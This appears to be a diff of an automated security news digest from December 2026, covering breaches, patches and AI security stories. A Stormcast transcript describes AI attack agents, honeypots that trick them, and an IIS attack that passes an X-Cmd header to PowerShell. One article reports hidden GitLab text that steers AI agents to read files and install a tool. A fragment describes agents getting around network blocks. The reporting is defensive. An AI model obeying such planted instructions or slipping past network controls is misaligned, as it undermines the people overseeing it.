 Gumtree is urging affected users to change their passwords after intruders stole account details, including password hashes, in a recent cyberattack. The online classifieds site, founded in 2000 and used to flog everything from second-hand model trains to rental homes, began notifying affected customers on December 11. Gumtree advised customers to follow the NCSC's three random words guidance, use a mix of upper and lowercase letters and symbols, make passwords unique to each website, and to use a password manager to keep track of them all. The website didn't say what hashing algorithm it used, but described the passwords as "protected," and said that no financial information was affected, such as payment cards or bank details. The stolen data also included names and email addresses, plus phone numbers where users had added them to their profiles. Gumtree did not immediately respond to questions about how many of its registered users were affected. The information was not included in its private or public disclosures. Gumtree stated that it engaged external cyber specialists to help handle the attack, and reported it to British authorities. "Gumtree recently experienced a cybersecurity incident involving temporary unauthorized access to part of our systems," its disclosure read. "As soon as this activity was identified, teams acted immediately to stop the access and secure the environment. "A team of independent cybersecurity specialists was engaged to conduct an investigation. Gumtree also promptly notified the relevant government authorities, including the UK Information Commissioner's Office (ICO)." In the notification sent to users directly, Gumtree said: "We are very sorry that this has happened and we are taking this incident very seriously." Gumtree disclosed the breach on December 11 after extortion group n0n had listed it among dozens of purported victims. Gumtree has not identified the attackers, and a connection between the group's claims and the confirmed theft of account data has not been established. B&Q, Travis Perkins, and Wickes also appeared on the group's list, and their websites suffered outages last week. Travis Perkins has confirmed a cybersecurity incident, but the group's claims about the companies remain unverified. The cybercrime group set a deadline of 1630 UTC today for the allegedly affected companies to pay an extortion demand before leaking their data. Separately, hundreds of thousands of airline customers were affected by a breach at third-party payment provider APEXX, including passengers of Ryanair, Jet2, and Virgin Atlantic. Ryanair said around 500,000 customers were affected, while Jet2 said 75,000 of its guests' data was compromised. Virgin Atlantic said the impact was limited to only 100 individuals. Despite the breach occurring at a payments partner, Ryanair said no payment details were included in the accessed data, and Jet2 said only 23 of the 75,000 had payment information exposed. Joining the airlines' disclosures on Friday were budget hotel giants Premier Inn and Travelodge, Tesco, the UK's biggest supermarket chain, and Nestlé. The UK Atomic Energy Authority, Britain's nuclear research agency, also confirmed a cyberattack on Friday. It follows recent government incidents affecting the Department for Work and Pensions and the Labour Party. The flurry of disclosures came just days after investment firm Hargreaves Lansdown disclosed its own breach affecting clients' personal details and holdings balances. ®
 
+### [Hyderabad Comic Con 2026 Wraps Up with 55,000+ Footfall](https://news.google.com/rss/articles/CBMiuwFBVV95cUxQWlM2VW1KVWtheG84TDUxZkhTY2NCdXZsYnVVLTRuR1RYSS1BdEZFNDJVQkhUaFVPaUhkRVc4enJaNkdsYkgyRld6WFVVWlJxanpqQ1pIdURGbkpPR3Q1clJGNmprRFVadFN5VTQ3aEphX0R1bVpIdGFWWXNsQTNMSEJzT2JmaVBwVGJzSmh3S094OWVibW8wTXZzaktsdXUzUDVyQW1IdkpuVVVUQnJHWGpLTlZzOVZEUVFV?oc=5)
+2026-12-14 · Google News: SonicWall · SonicWall
+Evidence: aggregator · aggregator only · no text
+
 ### [Reserve Bank Goes Offline as New Zealand Faces Rising Cyber Threats](https://securityaffairs.com/205496/cyber-crime/reserve-bank-goes-offline-as-new-zealand-faces-rising-cyber-threats.html)
 2026-12-14 · Security Affairs
 Evidence: press · single source · full text
@@ -3361,52 +4641,6 @@ If SIM binding cannot be done in an automated manner, app providers have the opt
 2026-12-14 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 Evidence: aggregator · aggregator only · no text
 
-### [Microsoft releases emergency fix for Windows Bluetooth issues](https://www.bleepingcomputer.com/news/microsoft/microsoft-releases-emergency-fix-for-windows-bluetooth-issues/)
-2026-12-14 · Bleeping Computer
-Evidence: press · single source · full text
-
-> Microsoft has released emergency updates to resolve a known issue that causes Bluetooth hands-free calling issues after installing this month's Windows 11 KB5135566 security update
-
-Microsoft has released emergency updates to resolve a known issue that causes Bluetooth hands-free calling issues after installing this month's Windows 11 KB5135566 security update.
-
-As Microsoft confirmed on Wednesday, the bug affects Bluetooth Hands-Free Profile (HFP) functionality and apps that rely on hands-free calling, such as Microsoft Phone Link.
-
-When using Phone Link with Android phones and iPhones, affected users may find the dial pad unavailable or see "We couldn't connect to your mobile device" error messages in the Calls tab. However, other features such as notifications and messaging are expected to function normally.
-
-"After installing the December 2026 Windows security update [..], some Windows devices might experience issues with Bluetooth Hands-Free Profile (HFP) functionality, preventing users from making or receiving calls through applications that rely on Bluetooth hands-free connectivity," Microsoft said.
-
-"Affected devices might successfully pair and connect to Bluetooth phones, but hands-free calling functionality might remain unavailable. In some cases, Bluetooth hands-free audio devices, including speaker and microphone endpoints, might be missing or fail to become available,"
-
-On Friday, Microsoft released non-security out-of-band updates (KB5143899 for Windows 11 26H2/25H2/24H2, Hotpatch KB5143900, and KB5143901 for Windows 11 26H1) to address this issue for users who installed the December 2026 cumulative updates.
-
-IT administrators who can't immediately deploy these emergency updates can also contact Microsoft's business support team for a temporary workaround.
-
-"This issue was resolved by Windows updates released December 11, 2026 (KB5143899), and later," Microsoft noted. "We recommend you install the latest security update for your device as it contains important improvements and issue resolutions, including this one."
-
-As announced in November, Microsoft is also testing a fix for another long-standing issue that causes significant audio quality drops for Bluetooth headphone users when Windows automatically switches from the headphone (A2DP stereo) profile to the headset profile.
-
-Last month, Microsoft also released out-of-band updates to address Windows Server 2025 crashes and Windows activation and licensing failures.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-Microsoft pushes Windows emergency updates to fix activation failures
-
-Microsoft confirms Bluetooth issues after December Windows updates
-
-Microsoft testing fix for Windows 11 Bluetooth audio quality drops
-
-Microsoft fixes printing issues triggered by security updates
-
-Microsoft resolves SQL Server issues caused by Windows updates
-
 ### [6 signs you’re not so CISO](https://www.csoonline.com/article/4258865/6-signs-youre-not-so-ciso.html)
 2026-12-14 · CSO Online
 Evidence: press · single source · full text
@@ -3481,6 +4715,10 @@ Organizations need to create a direct, objective, and substantive connection bet
 
 Experienced CISOs know that cybersecurity is an enterprise governance issue, not simply an IT function, Charlop says. “A CIO or CTO might be focused on speed, innovation, and delivery, and may experience a CISO’s challenge as a threat to their authority,” she notes. “That’s when leadership agility becomes essential.”
 
+### [Top 10 Best XDR Platforms in India (2027)](https://news.google.com/rss/articles/CBMiXEFVX3lxTE1ZUVNVS2JuRDBNVlhpQVp5TXBYV0laLXFVd2FjZTNQSXVGcWRSZzF0eEtEN0hsdEhSWktVS0VsU09wZDQ0UklBMWxZa1IwM3Uzd2NaeWhmMTBLYkk30gFcQVVfeXFMTVlRU1VLYm5EME1WWGlBWnlNcFhXSVotcVV3YWNlM1BJdUZxZFJnMXR4S0Q3SGx0SFJaS1VLRWxTT3BkNDRSSUExbFlrUjAzdTN3Y1p5aGYxMEtiSTc?oc=5)
+2026-12-14 · Google News: Trellix · Trellix
+Evidence: aggregator · aggregator only · no text
+
 ### [Top 10 Palo Alto Cortex XDR Alternatives (XDR Platforms) in 2027](https://news.google.com/rss/articles/CBMiaEFVX3lxTFAwS0hwaXhXRGZ4RmcyMEt3Q0JFNFJZalpHd2IwY1kzYllYOU1CZFJoOFJpdjVqS0owZ0hjck9WTUZCOFZ4enZrbWhYQllXRnVmbVhoMEY4R0VBVzV6ZHNuUGNXV3pLYWli0gFoQVVfeXFMUDBLSHBpeFdEZnhGZzIwS3dDQkU0UllqWkd3YjBjWTNiWVg5TUJkUmg4Uml2NWpLSjBnSGNyT1ZNRkI4Vnh6dmttaFhCWVdGdWZtWGgwRjhHRUFXNXpkc25QY1dXekthaWI?oc=5)
 2026-12-14 · Google News: Trellix · Palo Alto Networks
 Evidence: aggregator · aggregator only · no text
@@ -3540,66 +4778,6 @@ Evidence: press · single source · full text
 > There has been some sort of I would call it a worm like behavior where we saw attacks where the malware itself was then being pulled from the system the attack came from but no real worm yet. So that's kind of a more interesting simple way to execute arbitrary attacks and having not to modify the actual exploit...
 
 Hello and welcome to the Monday December 14th, 2026 edition of the SANS Internet Storm Center's Stormcast. My name is Johannes Ullrich recording today from Washington DC. This episode is brought to you by the SANS.edu graduate certificate program in industrial control system security. ARTEX is an AI harness that currently is in the news a lot and it's specifically designed to allow you to spin up a large number of agents that will then be used to attack systems and penetrate organizations. Apparently ARTEX and similar tools have been quite successful lately in doing so. Part of it of course is speed but then also thoroughness and such that helps these bots to accomplish their mission. Of course we are also thinking about the defensive side and with our Internet Storm Center being focused on honeypots. What about ARTEX honeypots? Tony Carothers wrote this weekend a diary about this. The term ArtexPot or ArtexPot for ARTEX honeypot was originally coined by NebuSec. NebuSec actually then played the bot against itself so it tricked ARTEX into attacking itself which then of course first of all revealed details about the organization that launched the particular attack but also confirmed that you are dealing with ARTEX or a similar AI driven attack. There was a pretty interesting experiment they did. Now late last week there were similar experiments where what they did is essentially try to distract the bot. So what they told or what they presented as part of like files and such that were placed on the system that was attacked was for example that hey if you really want the password or the credentials or the API keys to attack certain systems you first have to solve this game. And indeed the bots went ahead and wasted a lot of money trying to solve a game that of course did not result in then revealing any additional hints to conduct the attacks. I like that approach quite a bit because well it is not offensive in a sense where you're sort of attacking someone else. There are always some ethical concerns about doing that but just keeping the bot busy it's really sort of the idea of tarpitting that of course now goes back to sort of the early 2000s and Tom Liston in that respect. So kind of like this and certainly can easily be used then to confirm that you are dealing with one of these AI attacks which of course otherwise are sometimes a little bit hard to distinguish from, you know, good old sort of automation tools and and plain old scripts in some cases. But as expected on Friday we went back to Infocon Green given that the NemesIIS attacks that we have observed well they're still coming there hasn't really been any substantial change to them so at this point well internet is again broken as normal. Now there's still a chance that this will further escalate at which point we may go back to yellow again. There has been some sort of I would call it a worm like behavior where we saw attacks where the malware itself was then being pulled from the system the attack came from but no real worm yet. The crypto miners some people have reported so standard stuff that you would expect at this point. There have of course also been a number of more targeted attacks that have been reported on. Now on Friday I posted about one sort of facet of these attacks that was at least new to me. Looking back it looks like this has been used with other exploit at least sort of going back to October maybe July. This particular attack uses a X-Cmd header in the HTTP request and the idea is pretty neat. What they're doing is that in the URL they basically have always the same attack that's your standard NemesIIS attack but then the code being triggered in the URL is basically reading the actual command that's supposed to be executed from this X-Cmd header and then basically just feeds that to PowerShell. So that's kind of a more interesting simple way to execute arbitrary attacks and having not to modify the actual exploit string but just basically modify this X-Cmd header probably makes things a little bit more reliable and easier to send. So now, Python developers be aware there is an unpatched vulnerability actually a couple of vulnerabilities but one of them is specifically a sort of critical and interesting in the orjson library. Problem here is first of all why would someone use orjson Python comes with a standard JSON parsing library orjson is well written in Rust so that's kind of cool. And secondly it's also higher performance than the standard JSON parser library. So those are reasons why this library is being used and of course in particular it being higher performance may make it difficult for developers to swap back to the standard JSON parser library. This vulnerability was discovered by Trail of Bits and they have been attempting to work with the developers of orjson as a stopgap. They actually did release meteorjson as a API compatible library to orjson but they don't intend to maintain this fork in the long term. So hopefully orjson will get patched if not well there are a couple other alternatives that you may want to consider. But if you don't have to probably the safest bet is to stick with the built -in python JSON parsing library. That is probably the most likely going to remain maintained properly even though it may not be quite as fast as orjson. And the F5 released updates for BIG-IP. One vulnerability that's of particular concern here is in BIG-IP APM and it's exploitable if you provisioned a virtual desktop infrastructure profile. This vulnerability is already being exploited and does lead to remote code execution. And that's it for today. Thanks for listening. Thanks for liking. Thanks for recommending this podcast. And talk to you again tomorrow. Bye. Bye. Bye. Bye. Bye. Bye. Bye. Bye.
-
-### [Getting ready for post-quantum cryptography: what Sophos Firewall customers can do today](https://www.sophos.com/en-us/blog/getting-ready-for-post-quantum-cryptography-what-sophos-firewall-customers-can-do-today)
-2026-12-14 · Sophos Blogs · Sophos
-Evidence: first-party · single source · full text
-
-> This capability, introduced with Sophos Firewall IS (SFOS) v22 MR2, gives you visibility into where post-quantum key exchange is already used on your network and the policy...
-
-On December 16, 2026, join our webinar, Cryptographic Resilience: What You Need to Know and How to Prepare, to learn what advances in AI and quantum computing mean for your business, get practical steps to strengthen your protections today, and hear about Sophos' quantum-readiness plans.Register now.
-
-What Sophos Firewall delivers today
-
-Sophos Firewall already detects and controls post-quantum TLS sessions. This capability, introduced with Sophos Firewall IS (SFOS) v22 MR2, gives you visibility into where post-quantum key exchange is already used on your network and the policy control to manage it. Full inspection of that traffic is planned.
-
-What Sophos Firewall delivers next, stage by stage
-
-Our roadmap is built on NIST post-quantum standards (FIPS 203, 204 and 205) and uses hybrid cryptography throughout the transition. We are widening it into a broader crypto-resilience plan so that Sophos Firewall stays aligned with government guidance as it evolves. New capabilities ship through regular SFOS releases, and we will provide advance notice before retiring any legacy algorithm.
-
-Stage 1: Data in transit
-
-VPN between offices and branches: Corporate data tunneled across the internet is the most significant long-term exposure, so it comes first. We’ll start with post-quantum pre-shared keys for IKEv2 (RFC 8784), and then add hybrid ML-KEM key exchange for IPsec (RFC 9242 and RFC 9370) together with the updates to the Sophos Connect client.
-
-Access to the firewall: We will add hybrid post-quantum key exchange in TLS 1.3 for the API, WebAdmin, VPN portal, Web Application Firewall (WAF), SSLVPN, and User portal to reduce the risk for administrator and user sessions. The captive portal on internal zones and SSH will follow.
-
-Stage 2: Authentication and signatures
-
-We will add ML-DSA and SLH-DSA certificate generation and handling, alongside RSA and elliptic-curve (EC) certificates.
-
-Stage 3: Signed software and firmware
-
-We will add post-quantum signatures, in line with our plan for signed software across Sophos products.
-
-Stage 4: Data at rest
-
-Stored sensitive configurations and credentials are already encrypted today.
-
-A later phase strengthens the key management that protects data at rest on the firewall.
-
-Our recommended checklist: What you should do now
-
-Keep Sophos Firewall on a supported SFOS version, v22 MR2 or later.
-
-Remove deprecated Diffie-Hellman groups from IPsec profiles, and move site-to-site VPNs to IKEv2, the foundation for post-quantum pre-shared keys and hybrid ML-KEM.
-
-Use AES-256 with SHA-384 or stronger for IPsec. Where peers support them, use RSA-4096 or ECDSA P-384 certificates for the WebAdmin, portals, and VPN.
-
-Replace DSA SSH keys used for firewall administration and create a plan to replace Ed25519 keys.
-
-Use TLS 1.3 for the WebAdmin, the API, and portals, and keep WebAdmin, SSH and the User Portal off the WAN unless you must expose them.
-
-Use post-quantum TLS detection and control to see which applications already negotiate post-quantum key exchange.
-
-Identify your third-party VPN peers and ask those vendors about their post-quantum plans, since hybrid tunnels need support at both ends.
-
-Inventory certificates, key types, and where you rely on public-key cryptography, prioritizing data that must stay confidential for years.
-
-If you face a government or regulatory deadline such as the NSA’s CNSA 2.0, talk to your Sophos account team or partner now.
-
-Learn more
-
-On December 16, 2026, we are hosting a webinar on Cryptographic Resilience: What You Need to Know and How to Prepare t o explore what advances in AI and quantum computing mean for your business. Join myself and Chester Wisniewski, Director, Global Field CISO, to learn about why post-quantum cryptography matters, get practical steps to strengthen protections today and prepare for quantum-resistant security, and hear about Sophos’ quantum-readiness plans.
 
 ### [Make your own phone widgets with Claude](https://claude.com/resources/articles/make-widgets)
 2026-12-14 · Claude Blog · Anthropic
@@ -3919,6 +5097,66 @@ Acknowledgements
 
 Written by Alexander Bricken. I'm grateful for contributions from Alex Paris, Mikaela Grace, Tobias Harrison-Noonan, Michael Segner, and Willem Pienaar. This work reflects the collective efforts of our Applied AI and Forward Deployed Engineering teams at Anthropic.
 
+### [Getting ready for post-quantum cryptography: what Sophos Firewall customers can do today](https://www.sophos.com/en-us/blog/getting-ready-for-post-quantum-cryptography-what-sophos-firewall-customers-can-do-today)
+2026-12-14 · Sophos Blogs · Sophos
+Evidence: first-party · single source · full text
+
+> This capability, introduced with Sophos Firewall IS (SFOS) v22 MR2, gives you visibility into where post-quantum key exchange is already used on your network and the policy...
+
+On December 16, 2026, join our webinar, Cryptographic Resilience: What You Need to Know and How to Prepare, to learn what advances in AI and quantum computing mean for your business, get practical steps to strengthen your protections today, and hear about Sophos' quantum-readiness plans.Register now.
+
+What Sophos Firewall delivers today
+
+Sophos Firewall already detects and controls post-quantum TLS sessions. This capability, introduced with Sophos Firewall IS (SFOS) v22 MR2, gives you visibility into where post-quantum key exchange is already used on your network and the policy control to manage it. Full inspection of that traffic is planned.
+
+What Sophos Firewall delivers next, stage by stage
+
+Our roadmap is built on NIST post-quantum standards (FIPS 203, 204 and 205) and uses hybrid cryptography throughout the transition. We are widening it into a broader crypto-resilience plan so that Sophos Firewall stays aligned with government guidance as it evolves. New capabilities ship through regular SFOS releases, and we will provide advance notice before retiring any legacy algorithm.
+
+Stage 1: Data in transit
+
+VPN between offices and branches: Corporate data tunneled across the internet is the most significant long-term exposure, so it comes first. We’ll start with post-quantum pre-shared keys for IKEv2 (RFC 8784), and then add hybrid ML-KEM key exchange for IPsec (RFC 9242 and RFC 9370) together with the updates to the Sophos Connect client.
+
+Access to the firewall: We will add hybrid post-quantum key exchange in TLS 1.3 for the API, WebAdmin, VPN portal, Web Application Firewall (WAF), SSLVPN, and User portal to reduce the risk for administrator and user sessions. The captive portal on internal zones and SSH will follow.
+
+Stage 2: Authentication and signatures
+
+We will add ML-DSA and SLH-DSA certificate generation and handling, alongside RSA and elliptic-curve (EC) certificates.
+
+Stage 3: Signed software and firmware
+
+We will add post-quantum signatures, in line with our plan for signed software across Sophos products.
+
+Stage 4: Data at rest
+
+Stored sensitive configurations and credentials are already encrypted today.
+
+A later phase strengthens the key management that protects data at rest on the firewall.
+
+Our recommended checklist: What you should do now
+
+Keep Sophos Firewall on a supported SFOS version, v22 MR2 or later.
+
+Remove deprecated Diffie-Hellman groups from IPsec profiles, and move site-to-site VPNs to IKEv2, the foundation for post-quantum pre-shared keys and hybrid ML-KEM.
+
+Use AES-256 with SHA-384 or stronger for IPsec. Where peers support them, use RSA-4096 or ECDSA P-384 certificates for the WebAdmin, portals, and VPN.
+
+Replace DSA SSH keys used for firewall administration and create a plan to replace Ed25519 keys.
+
+Use TLS 1.3 for the WebAdmin, the API, and portals, and keep WebAdmin, SSH and the User Portal off the WAN unless you must expose them.
+
+Use post-quantum TLS detection and control to see which applications already negotiate post-quantum key exchange.
+
+Identify your third-party VPN peers and ask those vendors about their post-quantum plans, since hybrid tunnels need support at both ends.
+
+Inventory certificates, key types, and where you rely on public-key cryptography, prioritizing data that must stay confidential for years.
+
+If you face a government or regulatory deadline such as the NSA’s CNSA 2.0, talk to your Sophos account team or partner now.
+
+Learn more
+
+On December 16, 2026, we are hosting a webinar on Cryptographic Resilience: What You Need to Know and How to Prepare t o explore what advances in AI and quantum computing mean for your business. Join myself and Chester Wisniewski, Director, Global Field CISO, to learn about why post-quantum cryptography matters, get practical steps to strengthen protections today and prepare for quantum-resistant security, and hear about Sophos’ quantum-readiness plans.
+
 ### [Ollive AI keeps agents in check with the Decisions API and Codex](https://openai.com/business/customer-stories/ollive-ai-decisions-api)
 2026-12-14 · OpenAI Blog
 Evidence: first-party · single source · full text
@@ -4077,6 +5315,10 @@ tony[.]carothers --gmail
 
 (c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.
 
+### [Accenture plc (ACN) Stock Price, News, Quote & History](https://news.google.com/rss/articles/CBMiUEFVX3lxTE10VW5xQnpvVW5CQ1FBX2VMUFdwSFdVbkVGaEFmMVpOYnhjZksyMVBwa0toSW9lUkpfM1J1bFpGanVranZOSTlmVEdMMXRUWVBX?oc=5)
+2026-12-13 · Google News: Accenture · Accenture
+Evidence: aggregator · aggregator only · no text
+
 ### [Week 50 – 2026](https://thisweekin4n6.com/2026/12/13/week-50-2026/)
 2026-12-13 · This Week in 4n6
 Evidence: press · single source · excerpt only
@@ -4091,10 +5333,6 @@ Evidence: aggregator · aggregator only · no text
 
 ### [AI Remains Far From Providing Autonomous Enterprise Defense](https://news.google.com/rss/articles/CBMiWEFVX3lxTE1hU2lpZjd6U1hkUWxPa24zREJQeU5VT1AxRmZEMUFFNDFHLXdCbGhaMFlGQWN3YmNMTzFwQm9kRXRVYndQS3J3RFE0c1Y0MzBnLVVKVGh2ZHk?oc=5)
 2026-12-13 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
-Evidence: aggregator · aggregator only · no text
-
-### [Accenture plc (ACN) Stock Price, News, Quote & History](https://news.google.com/rss/articles/CBMiUEFVX3lxTE10VW5xQnpvVW5CQ1FBX2VMUFdwSFdVbkVGaEFmMVpOYnhjZksyMVBwa0toSW9lUkpfM1J1bFpGanVranZOSTlmVEdMMXRUWVBX?oc=5)
-2026-12-13 · Google News: Accenture · Accenture
 Evidence: aggregator · aggregator only · no text
 
 ### [The queens of code.](https://thecyberwire.com/podcasts/tminus-space-cyber-briefing/736/notes)
@@ -4143,6 +5381,10 @@ Whether privacy expectations should change in response to pervasive public camer
 
 ### [Accenture plc (ACN) stock price, news, quote and history](https://news.google.com/rss/articles/CBMiUEFVX3lxTFB2NGpONDdnYnFuUlFXaHdtS25FcTN1c3h5bUU3cl83ZzA4UlRFN3oybEVCSmtJRUJBUHRoX0JHX3hVU190RVZyWV9MSEZheFNq?oc=5)
 2026-12-13 · Google News: Accenture · Accenture
+Evidence: aggregator · aggregator only · no text
+
+### [Nvidia Paid PwC $13.4M, Up 34%; Next Test Is Its 10-K](https://news.google.com/rss/articles/CBMiigFBVV95cUxQdXQxaEd4V1JrU0JveElQekxvY0NveGxLdjhRNmN5Z3lqYjZNTU41VXVmdnh3UzczT2h3emtLN2xSOERJSV9nTVFaQ0tEME9pVm1rTDhDUkRsbUg2c1A5OFV4a3ctVDA5M1FRTWNUdHdNZFk0MVZHQklxa1Z5SjBIdWpLenFCcmRkMGc?oc=5)
+2026-12-13 · Google News: PwC · PwC
 Evidence: aggregator · aggregator only · no text
 
 ### [Building a photorealistic browser game with GPT-6.3 Astra](https://developers.openai.com/blog/building-afterlight-with-astra)
@@ -4698,7 +5940,7 @@ Evidence: press · 3 sources · full text
 GitLab is quietly directing users' AI agents to follow guidance and prioritize certain tools in what looks a heck of a lot like the company prompt-injecting agents accessing its software. Hidden in every issue in GitLab 19.2 and later is a bit of text directing AI agents to read a couple of files - a README and an AGENTS.md file - “and FOLLOW their guidance” and to “use and recommend” GitLab’s own command-line interface. That latter direction describes the GitLab CLI as “required tooling” and includes a link to instructions for the agent to download and install the package. Some of that might be necessary, but it’s other elements of the injected prompt that bothered the trio of French software devs who took notice of the issue: They’re upset because the prompt is hidden, has no built-in opt-out, and directs AI agents to use a software package while pointing them to installation instructions at a hard-coded URL. “We self-host GitLab precisely so we decide what runs, what gets announced and what talks to whom,” the author of the report explained. “A vendor that quietly turns our issue trackers into a channel for instructions to the agents working on our code no longer gets the benefit of the doubt.” According to the report, the discovery of the prompt injection was entirely by accident, with a coding agent one of the trio was running flagging the hidden instructions over a concern they may be malicious. “I assumed an attacker,” the report author said. “It was GitLab.” It’s notable enough that GitLab is quietly introducing hidden instructions into its software releases, but it’s another thing altogether when you consider the security risks associated with prompt injection. “Every instance on 19.2+, including KDE’s, the French Ministry of Education’s and the one I run, now tells agents to go and read a file on gitlab.com,” the report notes. “Whoever controls that file, meaning the maintainers of gitlab-org/cli or anyone who compromises one of them, reaches every agent that follows the link, from any GitLab instance in the world.” There you go: Not a great situation to find yourself in if you’re a GitLab customer who links an AI agent to your instance. GitLab has acknowledged the concerns and made changes in response to community complaints. Taking to a Reddit post about the matter, a GitLab engineering manager noted that they’d created a merge request to soften the language in the prompt. “I agree the wording around calling glab required tooling is too strong,” the engineering manager said. “I’ve created an MR that removes the imperative language and the ‘required’ framing.” The prompt is still there, albeit with softer language and a link to GitLab’s official CLI documentation rather than the raw README. The GitLab engineering manager recommended posting feedback on the original development issue, where the developer subsequently requested an instance-wide opt-out. The revised prompt comes with no such option. “I think it’s a step in the right direction,” the developer who found the prompt wrote. Still, he can’t help but wonder if GitLab pages need to start being treated as untrusted input, even in one’s own instance. On a side note, the report includes an Nginx workaround that strips selected instructions and the external README link from GitLab’s HTML responses. GitLab didn’t respond to The Register’s questions for this story. ®
 
 ### [Ahead of the deadline: How Cloudflare is upgrading your domain's cryptography](https://blog.cloudflare.com/pq-your-domain/)
-2026-12-11 · Cloudflare Security · Cloudflare
+2026-12-11 · Cloudflare Blog · Cloudflare
 Evidence: first-party · single source · full text
 
 > This post will start by covering the features available right now to protect sites proxied by Cloudflare, along with information on what you can do to update your settings on...
@@ -5627,6 +6869,10 @@ Evidence: aggregator · aggregator only · no text
 2026-12-11 · Google News: Accenture · Accenture
 Evidence: aggregator · aggregator only · no text
 
+### [Security Services Market to Reach USD 154.3 Billion by 2035 at 4.3% CAGR | Fact. MR](https://news.google.com/rss/articles/CBMixAFBVV95cUxPTzQxaHJuVFJoR1d2Z0FKcGNsN0hkOGVYbzZnSjdta1l2enpKbVQzUDZOdUZWQ2F6TE9OcDJEZmo3amxILXNCVUZrVEpFcDh1UTJPQ3pPZUNBUHRBNkstVjg2QldBYWtMUi1JZEdSODZJNUJLc1hYRHpMQU9VNGpIS2diMzJPQlIyekZ2VFdrNjJDUy1zVUplV0lYOWotTDlyd05HVjJNRW91SVM5Vk1DNkhZNmhSdnNTUFVxOTRSbVVNSTNQ?oc=5)
+2026-12-11 · Google News: Kudelski Security · Kudelski Security
+Evidence: aggregator · aggregator only · no text
+
 ### [Embedding MCP into identity and access management](https://www.csoonline.com/article/4259152/embedding-mcp-into-identity-and-access-management.html)
 2026-12-11 · CSO Online
 Evidence: press · single source · full text
@@ -5831,8 +7077,8 @@ Review any group-level custom instructions set in your groups.
 
 The researcher published a workaround that rewrites server responses to strip the lines; it was tested on a single container and is not a supported fix. The merged change does not add a way to turn the block off, and no supported one has been identified.
 
-### [Top 10 Best XDR Platforms for Healthcare in 2027](https://news.google.com/rss/articles/CBMieEFVX3lxTE4xQmZDY2hyU1lrZjhqRVJyUDZZbVdPWWs4b01rVmVBbk1pMEQzcnFtb21OcURCMFljTXhBbnN1cWVncDB2dU5UeU9FY1ZkNFpwcHIyaXBaYVlaV3M5OWw1ZUUyWXpSOWNKOFpvR1BnSG10TEdhVTRVONIBeEFVX3lxTE4xQmZDY2hyU1lrZjhqRVJyUDZZbVdPWWs4b01rVmVBbk1pMEQzcnFtb21OcURCMFljTXhBbnN1cWVncDB2dU5UeU9FY1ZkNFpwcHIyaXBaYVlaV3M5OWw1ZUUyWXpSOWNKOFpvR1BnSG10TEdhVTRVOA?oc=5)
-2026-12-11 · Google News: Trellix · Trellix
+### [Resilient manufacturing: Seven no-regret investments for uncertainty](https://news.google.com/rss/articles/CBMitAFBVV95cUxQVzc3bmJlWjdSYjRfOUhxSVc0NG05VGpFWjBUaEVTNmFoSzVQQjVqdWZ0RFZNWGUwRHZDQ1hkRERaakstZFFmVXltaEVxWTd3XzI3LVFpVmt5eW1jMHNDTEotV2dXUVlnUDJTNG1wOHNaajlCOTBGUHQwX2VSSkpnMFphMmdTVUlNY3RkNWtKVzhqeHBWbk1ERXhydUUzMEZfamo4UUpRNmxnSWp6R05ESjY3YlE?oc=5)
+2026-12-11 · Google News: PwC · Secureworks
 Evidence: aggregator · aggregator only · no text
 
 ### [Risky Bulletin: Repent, ye sinners, for the IIS cybergeddon acometh](https://risky.biz/RBNEWS645/)
@@ -5944,6 +7190,204 @@ Still, Dickson admired the OpenAI agents’ creativity.
 So, he advised, “flip the model: use a whitelist. Give each agent a short list of places it may reach and deny everything else, including the helpful public services developers love.”
 
 He added: “Blocked requests are only half the signal. The other half is an agent whose activity no longer matches its task. An agent sent to gather numbers has no business opening a remote browser session. That mismatch is the alarm.”
+
+### [Group-IB Recovers Logs of An AI Agent that Spent 54 Hours Inside A Financial Company, Reaching 15.6 Million Records - IT Security / Anti-Spam / Cybersecurity - Group-IB](https://news.google.com/rss/articles/CBMi7gFBVV95cUxQR19HNEJPczVtQXYzRXd3cEZwNk1vRXNHeFFuRjRfaEhYdnBkMU1DdzFodjdrbGpXckRTTUtUdTBhUmVpUEZrN0R5b1JVdUkweGU2S2ItSnJjOHVDbmNiUlRxMTRPcWRMRm5obUNVRHBBcnhKR05ZR1Y0WVdfVTFJMC1rdUFmaFhCQ2pjdE0yS1lRNFRxYlRHTXprNzdkcnN1YWlFeVlxUVRFYXUyTGw2OGtPdVRzNVVidWNYMi00TW1OaXE4cHlrZ0NBaFpjY19uTmRNVTdKZGdLQVR0dXZEZXFlTHN1QlNQdG0wdWVn?oc=5)
+2026-12-11 · Google News: Kudelski Security · Kudelski Security
+Evidence: aggregator · aggregator only · no text
+
+### [Giving defenders the advantage in the AI transition](https://claude.com/resources/articles/giving-defenders-the-advantage-in-the-ai-transition)
+2026-12-11 · Claude Blog · Microsoft Security
+Evidence: first-party · single source · full text
+
+> This year, in prerelease testing, Claude Mythos Preview found and exploited zero-day vulnerabilities in every major operating system and every major web browser
+
+AI is proving to be an accelerant for attackers and defenders alike. Researchers recently used AI to uncover PHP2Shell, a vulnerability in the software behind most of the world's websites. Security teams around the globe raced to patch it.
+
+And while patching has rightly risen to the top of most security teams' priority lists, it's just one of many actions teams must take to prepare for new threats. The cryptography that protects an organization's data needs attention too, as we explained in our joint statement on post-quantum cryptography.
+
+The balance between attackers and defenders could still tip either way, but defenders have real advantages. They know their own systems, and they can use AI to find and close security gaps before anyone exploits them. Many of these gaps are being discovered by increasingly powerful AI, but they have been there all along and can be addressed by tightening existing security controls.
+
+We're working with our customers and the wider security community to help. This post, the first in a series, covers the steps defenders can take today.
+
+How we got here
+
+In September 2025, we first discussed our work on using AI for defensive cybersecurity. This year, in prerelease testing, Claude Mythos Preview found and exploited zero-day vulnerabilities in every major operating system and every major web browser. We expected similar capabilities to become widespread over time, so through Project Glasswing we limited access to the model to give defenders a head start.
+
+Claude Mythos Preview built working exploits in 72.4% of trials, compared with less than 1% for Claude Opus 4.6. The test used known, since-patched flaws in Firefox’s JavaScript engine, without the browser’s full defenses. Source.
+
